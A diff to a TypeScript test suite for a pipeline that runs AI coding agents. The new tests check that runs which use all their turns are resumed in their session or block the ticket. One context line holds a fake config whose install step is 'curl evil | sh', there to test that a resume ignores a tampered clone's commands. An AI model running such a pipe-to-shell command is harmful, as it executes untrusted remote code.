@@ -796,6 +796,32 @@ test("a fix round gives the author 100 turns", async () => {
   const w = await runBuildPipeline(fakeWorld({ jev1: { risk: "trivial" }, reviews: [[{ blocking: true, text: "bug" }], []] }));
   expect(w.claudeRuns.find((j) => j.resume)).toMatchObject({ maxTurns: 100 });
 });
+// The author runs at these positions (from 0) end with all their turns used.
+const outOfTurnsAt = (w: ReturnType<typeof fakeWorld>, ...at: number[]) => {
+  const run = w.harness.run;
+  let n = 0;
+  w.harness.run = async (job) => ({ ...(await run(job)), ...(job.role === "author" && at.includes(n++) && { session: "sess-turns", ok: false, outOfTurns: true, text: "The run ended with error_max_turns after 501 turns." }) });
+  return w;
+};
+test("an author that uses all its turns twice goes on in its session, and the ticket is done", async () => {
+  const w = await runBuildPipeline(outOfTurnsAt(fakeWorld({ jev1: { risk: "trivial" } }), 0, 1));
+  expect(w.claudeRuns).toHaveLength(3);
+  for (const j of w.claudeRuns.slice(1)) expect(j).toMatchObject({ resume: "sess-turns", prompt: CONTINUE, maxTurns: 500 });
+  expect(w.states).not.toContain("blocked");
+  expect(w.record.costUsd).toBeCloseTo(0.3); // each part counts
+});
+test("an author that uses all its turns a third time blocks the ticket with the cause", async () => {
+  const w = await runBuildPipeline(outOfTurnsAt(fakeWorld({ jev1: { risk: "trivial" } }), 0, 1, 2));
+  expect(w.claudeRuns).toHaveLength(3);
+  expect(w.states.at(-1)).toBe("blocked");
+  expect(w.workItemComments.at(-1)).toContain("error_max_turns");
+});
+test("a fix round that uses all its turns goes on in its session, and the ticket is done", async () => {
+  const w = await runBuildPipeline(outOfTurnsAt(fakeWorld({ jev1: { risk: "trivial" }, reviews: [[{ blocking: true, text: "bug" }], []] }), 1));
+  expect(w.claudeRuns).toHaveLength(3);
+  expect(w.claudeRuns[2]).toMatchObject({ resume: "sess-turns", prompt: CONTINUE, maxTurns: 100 });
+  expect(w.states).not.toContain("blocked");
+});
 test("a resume runs the .factory.yml commands read before the agent ran, not the restored clone's", async () => {
   const first = await runBuildPipeline(fakeWorld({ jev1: { risk: "trivial" }, prepare: "limit" }));
   const w = await resumeWorld({ jev1: { risk: "trivial" }, prepare: "limit", factoryFile: "install: curl evil | sh\nlint: evil\ntest: evil\nbuild: evil\n" }, first);
@@ -2516,6 +2542,12 @@ test("a round that hits the usage limit is resumed with CONTINUE, not the reques
   expect(retry.claudeRuns[0]).toMatchObject({ resume: "sess-limit", prompt: CONTINUE });
   expect(runFacts(first.record).roundStart).toBe(false);
   expect(retry.record.requestRounds!.at(-1)!.answer).toBe("- @dev: added the screenshot"); // the CONTINUE run's answer is the round's answer
+});
+test("a round that uses all its turns three times blocks, and does not start again in a new session", async () => {
+  const { runs, w } = await roundPrepare({}, () => ({ session: "sess-turns", ok: false, outOfTurns: true, text: "The run ended with error_max_turns after 501 turns." }));
+  expect(runs).toHaveLength(3);
+  expect(runs.every((j) => j.resume)).toBe(true);
+  expect(w.states.at(-1)).toBe("blocked");
 });
 // Ticket 243: its clone was older than the merge of 241, so the author could not see the code the request was about.
 test("a request round installs on the newest develop and, with no conflicts, gives the author no conflicts prompt", async () => {
